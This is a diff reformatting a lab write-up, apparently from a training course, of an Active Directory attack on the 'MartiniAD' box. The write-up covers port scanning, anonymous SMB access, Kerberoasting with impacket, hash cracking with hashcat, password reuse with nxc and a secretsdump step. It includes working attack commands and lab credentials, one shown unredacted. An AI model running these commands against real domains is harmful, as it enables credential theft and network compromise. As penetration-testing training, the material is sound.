@@ -1,6 +1,21 @@
-# Enumeration
+---
+description: >-
+  An adult beverage company "Martini Bars" recently had a corporate breach and
+  the compliance and risk team dictates they perform a penetration test at one
+  of their branch offices. The Hack Smarter team
+tags:
+  - smb
+  - kerberoasting
+  - password-reuse
+---
 
-## rustscan
+# MartiniAD
+
+{% embed url="https://www.hacksmarter.org/courses/8da0b008-7692-4c3f-a861-b7a02a536e7b" %}
+
+## Enumeration
+
+### rustscan
 
 ```
 rustscan -a 10.0.21.38 -- -sC -sV -Pn
@@ -192,7 +207,7 @@ Host script results:
 
 ```
 
-## SMB
+### SMB
 
 ```
 smbclient -L //10.0.21.38 -N
@@ -238,9 +253,9 @@ creds
 mprice:*martini*
 ```
 
-## Kerberos
+### Kerberos
 
-### Kerberoasting
+#### Kerberoasting
 
 ```
 impacket-GetUserSPNs DRY.MARTINI.BARS/mprice:'*martini*' -dc-ip 10.0.21.38 -request
@@ -259,7 +274,7 @@ $krb5tgs$23$*ATHENA_SVC$DRY.MARTINI.BARS$DRY.MARTINI.BARS/ATHENA_SVC*<REDACTED>
 
 ```
 
-#### Cracking
+##### Cracking
 
 ```
 └─# hashcat -m 13100 krb_hash.txt /usr/share/wordlists/rockyou.txt -O
@@ -331,7 +346,7 @@ Started: Wed Dec  2 20:48:53 2026
 Stopped: Wed Dec  2 20:48:55 2026
 ```
 
-# Password reuse
+## Password reuse
 
 ```
 └─# nxc smb 10.0.21.38 -u mprice -p '<REDACTED>' --users
@@ -347,7 +362,7 @@ SMB         10.0.21.38      445    DC01             ATHENA_SVC                  
 SMB         10.0.21.38      445    DC01             [*] Enumerated 6 local users: DRY
 ```
 
-- The above cracked password has reused for the user `athena.t0` which pwned the machine
+* The above cracked password has reused for the user `athena.t0` which pwned the machine
 
 ```
 └─# nxc smb 10.0.21.38 -u athena.t0 -p <REDACTED>
@@ -355,6 +370,6 @@ SMB         10.0.21.38      445    DC01             [*] Windows 11 / Server 2025
 SMB         10.0.21.38      445    DC01             [+] DRY.MARTINI.BARS\athena.t0:1dirtymartini (Pwn3d!)
 ```
 
-## Secretsdump
+### Secretsdump
 
-![Secretsdump](MartiniAD/image.png)
+![Secretsdump](<../.gitbook/assets/image (7).png>)
